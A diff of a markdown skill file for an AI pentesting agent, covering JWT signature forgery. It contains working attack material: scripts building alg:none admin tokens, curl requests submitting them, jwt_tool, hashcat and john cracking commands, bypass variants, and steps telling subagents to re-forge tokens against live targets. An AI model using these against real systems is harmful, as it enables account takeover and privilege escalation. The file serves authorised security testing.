@@ -137,107 +137,292 @@ This agent works alongside the openswarm MCP server and WSTG methodology:
 - **Execution mode**: If the user has a declared scope in openswarm (`findings_init()`), you may compose commands for the user to run.
 
 ## Skill Methodology (Inlined)
-
 ## Crown Jewel Targets
 
-A JWT is `header.payload.signature`, each base64url. The signature is the only thing stopping you from editing the payload (your identity/role) and replaying it. It pays **High/Critical** when the verifier can be tricked into accepting a token you forged — so you become another user or an admin without their secret.
+JWT cryptographic forgery is the class where an attacker produces a token the target accepts even though the attacker does **not** possess the legitimate signing secret. The identity assertion is attacker-producible in one request with no interaction with any legitimate user — a forge-an-admin-token Critical. The sibling note `hunt-jwt-confusion` owns header-driven key/algorithm confusion (`kid`/`jku`/`x5u` spoofing and JWT claim/`exp`/`nbf` handling); this skill owns the *cryptographic* failures: signature stripping (`alg: none`), blank/null/empty signature acceptance, weak or predictable signing secrets (offline cracking, hardcoded secrets), and library crypto flaws. Where the two classes coincide (alg:none, RS256→HS256) this skill keeps the crypto-forgery framing and defers to `hunt-jwt-confusion` for the header-driven surface.
 
-Two classic, generic verifier flaws:
+**Highest-value chains:**
+- **Signature not enforced** — `alg: none` honored, blank/null/empty signature accepted, or verification omitted on a code path (refresh/registration) → forge identity with zero key material (Critical)
+- **Weak/predictable/hardcoded secret** — HMAC secret is a dictionary word, a default value shipped in firmware/example code, or derived from predictable input → offline crack once, forge tokens for the secret's whole lifetime (Critical)
+- **Algorithm dispatch from the unverified header** — `algorithms=[...]` omitted or derived from the attacker's header → `none`/HS-downgrade accepted (Critical)
+- **Blank shared secret** — server signs with `secret=""` → every token ever issued is forgeable (Critical)
+- **Null/empty signature acceptance** — verifier checks signature *presence* but never cryptographic validity (Critical)
 
-- **`alg:none`** — the verifier trusts the token's own `alg` header. Set `alg:"none"`, drop the signature, edit the payload (e.g. `role:"admin"`, another user's `id`/`email`). A broken verifier skips signature checking.
-- **RS256 → HS256 key confusion** — the token is signed RS256 (asymmetric). The RSA **public** key is, by definition, public. If the verifier lets you choose HS256, it will use that public key as the HMAC *secret* — which you also know. Sign an edited payload with HS256 using the public key and it validates.
+**Asset types that pay most:**
+- Any service authenticating via `Authorization: Bearer` JWT or JWT-shaped auth cookie
+- HMAC-signed (HS256/384/512) token pipelines (offline crackable)
+- Firmware/appliance management APIs with hardcoded `JWT_SECRET`-style constants (Cisco IOS XE Wireless Controller class)
+- Libraries/endpoints that call `verify(token, key)` without a pinned `algorithms=` argument
+
+---
 
 ## Attack Surface Signals
 
 ```
-Login/token responses containing  "token":"eyJ..."   or  Set-Cookie: token=eyJ...
-Authorization: Bearer eyJ...    on authenticated requests
-A JWKS / public-key endpoint:   /.well-known/jwks.json, /jwks, public-key in the JS bundle
+Authorization: Bearer eyJ...  (JWT-shaped header/cookie)
+HS256/HS384/HS512 tokens (HMAC — offline crackable)
+Microservice / appliance APIs minting their own tokens
+Endpoints that refresh or re-issue tokens (refresh path often skips verify)
+Source/firmware/JS bundles containing JWT_SECRET, secret, jwtsign, etc.
+jwt.decode(token, key) with algorithms unset or derived from the header
 ```
 
-Decode the header (base64url the first segment). `"alg":"RS256"` → try key confusion. Any alg → always try `alg:none` first; it's free.
+**Error / fingerprint signals:**
+```
+Signature verification failed   (real verify path — probe further)
+Token signature invalid         (real verify path)
+jwt header missing / malformed signature
+Token accepted with an EMPTY signature segment (verify checks presence only)
+```
+
+**Behavioral signals:**
+- `alg: none` token returns a *different* error than a bad-signature token (dispatch-on-alg → SINK)
+- Blanking the signature changes the response (presence-only check)
+- Two tokens signed with an empty secret verify identically (blank-secret class)
+- A 32-byte secret guess cracks offline in seconds against rockyou (weak-secret class)
+
+---
 
 ## Step-by-Step Hunting Methodology
 
-**Never hand-encode base64 — use a purpose-built tool so encoding/signing is correct:** **jwt_tool** (`jwt_tool <token> -T` to tamper interactively, `-X a` for alg:none, `-X k -pk public.pem` for key confusion), Burp's **JWT Editor** extension, or a few lines of **PyJWT**.
+### Phase 1 — Decode an issued token and map the consumer
 
-**alg:none — become admin / another user**
-```
-header:    {"alg":"none","typ":"JWT"}
-payload:   {"data":{"id":1,"email":"admin@target.example","role":"admin"}}
-signature: (empty — keep the trailing dot:  header.payload. )
-```
-Some verifiers reject lowercase `none` but accept `None`/`NONE`/`nOnE` — try case variants.
+```bash
+# Capture any JWT the target issues; record alg, kid, and the identity/privilege claims.
+python3 - <<'EOF'
+import base64,json,sys
+t=sys.argv[1]
+for s in t.split('.')[:2]:
+    s+='='*(-len(s)%4)
+    print(json.dumps(json.loads(base64.urlsafe_b64decode(s)),indent=2))
+EOF 'eyJ...'
 
-**RS256 → HS256 key confusion — once you have the RSA public key**
-```
-1. Obtain the server's RSA public key as PEM. Sources: /jwks.json or
-   /.well-known/jwks.json (convert the JWK to PEM), a public-key file in the JS
-   bundle, or recover it from two captured tokens (e.g. jwt_tool / rsa_sign2n).
-2. Re-sign an EDITED payload with HS256, using that PEM as the HMAC secret:
-      jwt_tool <token> -X k -pk public.pem
-   payload edit:  {"sub":"administrator"}   (or role:"admin" / another user's id)
+# Identify the endpoints consuming it (Authorization position, cookie name, refresh flow).
 ```
 
-**kid header injection — verifier loads the HMAC key from a FILE named by `kid`**
-```
-header:  {"alg":"HS256","kid":"../../../../../../../dev/null"}
-secret:  ""     (contents of /dev/null = empty string → sign HS256 with an empty secret)
-payload: {"sub":"administrator"}
-```
-Traverse out of the keys directory first. `kid` can also carry SQLi / command injection / SSRF if the key lookup hits a DB / shell / URL — same idea: `kid` is attacker-controlled and reaches a dangerous sink.
+### Phase 2 — Probe signature stripping (`alg: none`)
 
-**jku / x5u header injection (RS256) — verifier fetches the public key from a URL in the token**
-```
-1. Host a JWKS containing a public key you control, on a server the verifier can reach.
-2. Set the token's `jku` (or `x5u`) header to that URL and sign the edited payload
-   with YOUR matching private key.
-3. If the verifier allowlists jku hosts, chain an open-redirect or SSRF-reachable
-   path on the target's OWN domain so the fetch resolves to your JWKS.
+```bash
+# header {"alg":"none","typ":"JWT"} + forged payload + blank signature (trailing dot)
+# Or omit the trailing dot for lenient parsers.
+PAYLOAD=$(python3 - <<'EOF'
+import base64,json
+h=base64.urlsafe_b64encode(json.dumps({"alg":"none","typ":"JWT"}).encode()).rstrip(b'=').decode()
+p=base64.urlsafe_b64encode(json.dumps({"sub":"admin","role":"admin"}).encode()).rstrip(b'=').decode()
+print(f"{h}.{p}.")
+EOF
+)
+curl -s -o /dev/null -w '%{http_code}\n' -H "Authorization: Bearer $PAYLOAD" $TARGET/api/protected
+
+# Variants for string filters: None, NONE, nOnE, nonE, " none", "none ", "none/HS256",
+# and array form {"alg":["none","HS256"]}. Automate with: python3 jwt_tool.py <tok> -X a
 ```
 
-Match the `payload` shape to a REAL token from the app (decode one first) — keep its claim names, only change identity/role. A payload the app can't parse fails for the wrong reason and wastes the attempt.
+### Phase 3 — Probe null / blank / empty signature acceptance
+
+```bash
+# Null signature (ServiceStack class): blank the signature segment entirely
+python3 jwt_tool.py <token> -X n
+
+# Blank/empty shared secret (InfluxDB class): secret="" → HMAC of empty string
+python3 jwt_tool.py <token> -X b
+# For secret="", HMAC-SHA256("", header.payload) is a FIXED signature; forge role: admin.
+# (Reference value for the common test payload: rpOjSoJBjZzifWAc-MBQ4UVS9tOY7gJV8cN0j6bN1oA)
+```
+
+### Phase 4 — Offline weak-secret cracking
+
+```bash
+# Capture one HS256/384/512 token, crack OFFLINE (no traffic to target):
+hashcat -m 16500 capture.jwt rockyou.txt            # mode 16500 = JWT
+john --format=jwt --wordlist=rockyou.txt capture.jwt
+python3 jwt_tool.py capture.jwt -C -d rockyou.txt
+
+# Try short targeted lists too: brand/app name, portswigger-style "secret1",
+# app JWT_SECRET, default config values. A 256-bit random secret is the OWASP floor;
+# many integrations ship far shorter secrets.
+# On crack: mint a forged admin token and submit it.
+```
+
+### Phase 5 — Probe hardcoded / predictable secrets
+
+```bash
+# Static: grep published source/firmware/JS bundles for secret-like constants:
+#   JWT_SECRET, jwtSecret, "notfound", signingKey, hmacSecret
+#   (Cisco IOS XE Wireless Controller shipped "notfound"; Parse Server used the OAuth
+#    auth_code as the signing secret — CVE-2026-27804.)
+# Empirical: sign a token with each candidate constant and submit; a 200 = hit.
+```
+
+### Phase 6 — Probe algorithm-dispatch and empty-alg handling
+
+```bash
+# Sink pattern: algorithms read from the UNVERIFIED header instead of server config:
+#   alg = jwt.get_unverified_header(token)["alg"]; jwt.decode(token, key, algorithms=[alg])
+#   → alg:none / HS-downgrade accepted when none is permitted or algorithms is unset.
+
+# Empty/unknown alg handling (HarbourJwt/Authlib classes): set alg to "", a garbage
+# string, or none and blank the signature; note whether the server error flips to accept.
+# HS-downgrade: keep RS256 server config, flip header to HS256, sign with the public key
+# bytes in the EXACT server-side byte format (X.509 PEM vs PKCS1 vs DER vs JWK text,
+# incl. trailing newlines). jwt_tool.py <token> -X k -pk public_key.pem
+```
+
+### Phase 7 — Diff against baseline and reproduce
+
+```bash
+# Acceptance = forged-token request returns the SAME authenticated payload/status
+# as the real-token baseline request; rejection = pre-auth 401/403.
+# Two consecutive identical acceptances of the SAME forged token = reproduction.
+```
+
+---
 
 ## Payload & Detection Patterns
 
-```bash
-# Decode a real token first
-jwt_tool eyJhbGciOiJSUzI1NiJ9...  -d
-# Or base64url-decode the header segment
-echo 'eyJhbGciOiJSUzI1NiJ9' | base64 -d
-
-# alg:none
-jwt_tool <token> -X a
-# RS256 -> HS256 key confusion (public.pem = the RSA public key)
-jwt_tool <token> -X k -pk public.pem
-# kid -> file read for HMAC key (empty secret)
-python3 -c "
-import jwt
-print(jwt.encode({'sub':'administrator'}, '', algorithm='HS256', headers={'kid':'../../../../../../dev/null'}))"
+**Signature-stripping / blank-signature payloads:**
+```
+{"alg":"none","typ":"JWT"}.<forged payload>.            (trailing dot, empty sig)
+{"alg":"none","typ":"JWT"}.<forged payload>             (no trailing dot — lenient parsers)
+{"alg":"","typ":"JWT"} / {"alg":"garbage","typ":"JWT"}  (empty/unknown-alg classes)
+header.payload.  → jwt_tool -X n   (null signature)
+secret=""        → jwt_tool -X b   (blank shared secret; fixed HMAC)
 ```
 
-## Bypass Techniques
+**Weak-secret commands:**
+```
+hashcat -m 16500 capture.jwt rockyou.txt
+john --format=jwt --wordlist=rockyou.txt capture.jwt
+python3 jwt_tool.py capture.jwt -C -d rockyou.txt
+```
 
-- **`alg` case variants** — `none`, `None`, `NONE`, `nOnE`.
-- **Key confusion** — RSA public key used as an HMAC secret; the public key is public by definition.
-- **`kid` header injection** — file path traversal to a known/empty file; also SQLi/CMDi/SSRF if the key lookup hits a DB/shell/URL.
-- **`jku`/`x5u` header injection** — fetch the public key from an attacker-controlled JWKS URL; chain an open-redirect/SSRF if jku hosts are allowlisted.
+**Detection responses:**
+```
+# Confirmed forgery:
+forged-token request returns the same authenticated payload/status as the real-token baseline,
+or performs a privileged action the forged claims entitle.
+
+# Confirmed crypto dispatch-on-alg:
+alg:none / HS-downgrade token produces a DIFFERENT error class than a genuinely bad signature.
+
+# Confirmed blank/empty secret:
+token signed with secret="" or null signature accepted → every token forgeable.
+```
+
+**Oracle rules:** 1) collect the baseline normal authed response first; 2) the oracle is always "does the forged token get treated as valid/authenticated?" — the application's authorization decision, never the library return value; 3) two consecutive identical acceptances of the same forged token = reproduction; 4) error-message differences are signal, not proof.
+
+---
 
 ## Common Root Causes
 
-1. **Verifier trusts the token's own `alg` header** instead of a server-side allowlist (alg:none, key confusion).
-2. **Public keys used as HMAC secrets** — no separation of asymmetric vs symmetric algorithms.
-3. **Attacker-controlled `kid` reaches the filesystem/DB/URL** — unvalidated key-lookup input.
-4. **No `jku`/`x5u` host allowlisting** — verifier fetches key material from arbitrary URLs.
-5. **Missing `typ`/algorithm validation** — anything that isn't strictly pinned to one safe algorithm.
+1. **Signature verification skipped or absent on a code path** — `alg: none` honored by lenient parsers, verification omitted on token refresh or registration endpoints (#736522, #2536758, #2472798, #1328546).
+2. **`algorithms` left unset or derived from the attacker's header** — `get_default_algorithms()`, pre-9 jsonwebtoken defaults, Authlib's `alg:none` refactor, HarbourJwt empty-alg fallback (CVE-2022-23540, CVE-2022-29217, CVE-2026-28802, CVE-2026-23993).
+3. **Blank/null/empty signature or blank shared secret accepted** — presence-only signature checks; `secret=""` (CVE-2019-20933, CVE-2020-28042).
+4. **Weak, predictable, or hardcoded signing secrets** — dictionary words, default config values shipped in product/firmware, predictable inputs used as secret material (CVE-2025-20188, CVE-2026-27804, #896649).
+5. **No rotation/revocation of recovered or exposed secrets** — once a secret is cracked it stays valid for the whole secret lifetime.
+6. **Algorithm-family dispatch on the header claim** — RS256 server config but header-requested HS256 accepted with the RSA public key as the HMAC secret (CVE-2015-9235, CVE-2016-10555, CVE-2023-48223, CVE-2026-48526).
 
-## Chains & Compositions
+---
 
-- **JWT forgery → IDOR/mass data access** (`hunt-idor`) — forge a token for another user's `id` and read their objects.
-- **JWT forgery → privilege escalation** — forge `role:"admin"` and reach admin endpoints; the objective is cross-identity data access, not merely a 200 on your own account.
-- **JWT forgery → SSRF** (`hunt-ssrf`) — `jku`/`kid` pointing at internal URLs makes the verifier fetch internal resources.
-- **`hunt-ato`** — JWT forgery is one ATO path (own another user's session/identity).
-- **`hunt-api-misconfig`** — non-crypto JWT mishandling (token in response, no expiry, etc.).
+## Bypass Techniques
+
+- **`alg:none` encoding evasion** — whitespace variants (`" none"`, `"none "`), mixed case (`None`/`NONE`/`nOnE`), `none/HS256` combined, array-form `["none","HS256"]`, and trailing-dot omission for lenient parsers.
+- **Null/blank signature** — blank the whole signature (`-X n`) or use `secret=""` HMAC (`-X b`); the blank-secret HMAC for a given payload is a fixed value, forge it directly.
+- **Offline cracking** — `hashcat -m 16500` / `john --format=jwt` against rockyou plus short brand-specific wordlists; no server traffic, hard to detect; once cracked, forge offline forever.
+- **Hardcoded-secret mining** — grep source/firmware/JS bundles for `JWT_SECRET`-style constants; test known defaults (Cisco `notfound` class).
+- **HS-downgrade byte-format matching** — sign HS256 with the public key in *every* candidate format (X.509 PEM, PKCS1, DER, JWK text, with/without trailing newline); only the format matching the server's stored key verifies.
+- **Empty/unknown-alg fallback** — set `alg` to `""` or garbage; some verifiers treat any unknown alg as signature-unenforced (HarbourJwt class).
+- **Refresh-path verification skip** — trigger a token refresh with a self-crafted token to reach the unverified code branch (#736522).
+
+---
+
+## Gate 0 Validation
+
+Before reporting, you must demonstrate ONE of these with a full request→response pair, reproduced more than once:
+
+1. **A live forged token accepted by the target's auth middleware**, produced without the signing key: `alg:none` with stripped signature, null/blank signature, HS256 signed with the recovered/retrieved public key, or an HS token signed with a cracked/hardcoded secret.
+2. **Capture request→response pairs**: (1) baseline request with a real token → authenticated payload; (2) identical request with the forged token carrying the elevated/forged `sub`/`role` → the *same* authenticated payload or a distinct privileged action performed. Both HTTP messages captured.
+3. For weak-secret findings, evidence must include the **exact cracking command + wordlist hit** (e.g. `hashcat -m 16500 ... rockyou.txt` → secret) and the forged token derived from it.
+4. For key-confusion findings, evidence must include **how the public key was obtained** and the **exact key format** used to sign (byte-format mismatch is the usual pass/fail flip).
+
+**NOT EXPLOITED (at most POTENTIAL):**
+- A token you decoded or signed yourself (self-decoding proves nothing)
+- Library version strings, error-message differences alone, or an HTTP 401-turned-403
+- A hashcat run that ends with no crack
+- Any demonstration that stops at the crypto layer without a server-side acceptance of the forged identity
+
+Severity guide: forge-admin-token auth bypass (Critical, CVSS 9.8); single-account token forgery (High 8.1); hardcoded-secret API forgery with arbitrary-file upload (Critical, CVSS 10.0 Cisco class); offline-crackable weak secret (High 7.5).
+
+---
+
+## Real Impact Examples
+
+**Scenario A — Cisco IOS XE Wireless Controller hardcoded secret (CVE-2025-20188).** The management API shipped a hardcoded JWT signing secret (`notfound`); attackers minted valid tokens and uploaded arbitrary files — long-lived forged credentials with CVSS 10.0. Lesson: a constant secret in firmware is a permanent backdoor; test every candidate default.
+
+**Scenario B — ServiceStack null-signature acceptance (CVE-2020-28042).** A JWT with a blank signature segment passed validation — the verifier checked signature presence, never validity. Every token was forgeable. Lesson: probe the empty signature before assuming any crypto runs.
+
+**Scenario C — Node.js refresh-path verification omission (#736522).** When a token was refreshed, the module's signature-validation code path was skipped, so a self-crafted token yielded an identity token with arbitrary (including admin) claims. Lesson: test the refresh flow as a separate verify path.
+
+**Scenario D — InfluxDB blank shared secret (CVE-2019-20933).** Tokens signed with an empty shared secret were accepted. Lesson: `secret=""` is forgeable for every token ever issued; probe the blank-secret class alongside null-signature.
+
+**Scenario E — Predictable signing secret on Mail.ru (smena.samokat.ru) (#896649).** A weak/predictable secret was recovered and used to mint arbitrary valid tokens. Lesson: capture any HS token and crack offline — cheap and silent.
+
+---
+
+## Disclosed Report Citations
+
+Distilled from 6 verified public HackerOne JWT-forgery disclosures and 14 verified CVEs (all confirmed against HackerOne report text, NVD, or GitHub Advisory). Coverage: **6 cited-by-ID + 14 CVEs + 0 fabricated**. Excluded as unverifiable/out-of-class: #1270052, #572786, #835106, #1598545, #1210790, CVE-2020-28637, CVE-2022-21449.
+
+**HackerOne reports:**
+- **#1210502** — 8x8 / Jitsi Meet: RS256→HS256 key confusion — HS256 token signed with the public key accepted (Root Cause 6).
+- **#736522** — Node.js modules (`authmagic-time-simple`): signature never verified on token refresh → self-crafted token accepted (Root Cause 1).
+- **#2536758** — Automattic: unsigned JWT accepted (registration bypass) → arbitrary account registration/auth (Root Cause 1).
+- **#2472798** — Automattic: unsigned JWT bypasses verification (related) — extended-access login endpoint omits signature validation → account hijack (Root Cause 1).
+- **#1328546** — TikTok: JWT not verified properly → remote authentication bypass (Root Cause 1).
+- **#896649** — Mail.ru (smena.samokat.ru): predictable JWT signing secret → arbitrary token minting (Root Cause 4).
+
+**CVEs:**
+- **CVE-2015-2951** — `jwt-simple`/node-jose class: `alg: "none"` — signature stripped, verifier accepts (the canonical `-X a` mapping).
+- **CVE-2015-9235** — `jsonwebtoken` < 4.2.2: algorithm not enforced — RSA public key usable as HS256 HMAC secret. 9.8, CWE-327/20.
+- **CVE-2016-10555** — `jwt-simple` ≤ 0.3.0: `decode()` doesn't enforce algorithm → full auth bypass. 6.5.
+- **CVE-2019-20933** — InfluxDB < 1.7.6: JWT signed with an empty shared secret accepted. CWE-287.
+- **CVE-2020-28042** — ServiceStack < 5.9.2: null/empty signature accepted. CWE-347 (canonical `-X n`).
+- **CVE-2022-23540** — `jsonwebtoken` ≤ 8.5.1: verify without explicit `algorithms` → `none` handling accepted. 7.6.
+- **CVE-2022-23541** — `jsonwebtoken` ≤ 8.5.1: key-retrieval misconfig permits HS256 verification of asymmetric-signed tokens (kid cousin).
+- **CVE-2022-29217** — PyJWT < 2.4.0: non-blocklisted public-key formats accepted as HS256 secrets. 7.5.
+- **CVE-2023-48223** — `fast-jwt` < 3.3.2: algorithm confusion via `none`/HS paths and PEM-matching gaps → forged HS256.
+- **CVE-2025-20188** — Cisco IOS XE Wireless Controller: hardcoded JWT secret `notfound` → mint tokens + arbitrary file upload. CVSS 10.0.
+- **CVE-2026-27804** — Parse Server: Google OAuth `auth_code` accepted as the JWT signing secret → forged admin token.
+- **CVE-2026-28802** — Authlib 1.6.0–1.6.5: `alg: "none"` with blank signature passes `jwt.decode` after refactor regression.
+- **CVE-2026-48526** — PyJWT: attacker-controlled JOSE/JWK key material accepted as HMAC secret when mixed algorithm families enabled.
+- **CVE-2026-23993** — HarbourJwt: unknown or empty `alg` disables signature enforcement → empty signature accepted.
+
+**Excluded (unverifiable / out of class):**
+- **#1270052, #572786, #835106, #1598545, #1210790** — aggregator/playbook-only citations (bugbounty.info/BreachVex) with no findable HackerOne page, title, or disclosure content.
+- **CVE-2020-28637** — node-jose blank-password class; cve.org record reserved with no confirmed NVD text this session; conceptually covered by CVE-2019-20933/CVE-2020-28042.
+- **CVE-2022-21449** — Java ECDSA "psychic signatures"; real but not a JWT-alg/algorithm-dispatch failure.
+
+---
+
+## Validation Subagent
+
+Before logging a finding, spawn a dedicated subagent to independently confirm exploitability:
+
+1. Pass all evidence (endpoint, forged token, request→response pairs, cracking command/hit or key-format details) to the subagent.
+2. The subagent must independently **forge and re-submit** the token to the live target and confirm the authenticated/privileged response — not restate the hypothesis.
+3. For weak-secret findings, the subagent must re-run the crack from the captured token and independently derive the forged token.
+4. Only after validation succeeds, capture evidence, assign severity, and log the finding.
+
+This gate prevents "token decodes in my own script" and "error message changed" false positives from entering the report.
+
+## Related Skills & Chains
+
+- **`hunt-jwt-confusion`** — sibling class for header-driven confusion (`kid`/`jku`/`x5u` spoofing, key-resolution sinks, `jku`-as-SSRF); the two cover JWT trust-breaks split by crypto-dispatch failure vs header-driven confusion.
+- **`hunt-ato`** — a forged JWT is the most direct account-takeover primitive: forge `sub` → victim session; forge `role: admin` → privilege escalation.
+- **`hunt-api-misconfig`** — token lifecycle, missing auth on API endpoints, and JWT handling gaps that pair with forgery.
+- **`hunt-brute-force`** — offline secret cracking shares the offline-cracking toolchain (hashcat/john) and weak-secret mindset.
+- **`security-arsenal`** — `jwt_tool` (`-X a/n/b/k`), `hashcat -m 16500`, `john --format=jwt` workflows.
+- **`wstg`** — WSTG-ATHN-03 (test for weak/insecure token handling) and WSTG-CRYP-01/02 are the governing tests; use `validate_poc()` and `log_finding()` per the standard workflow.
 
 ---
 
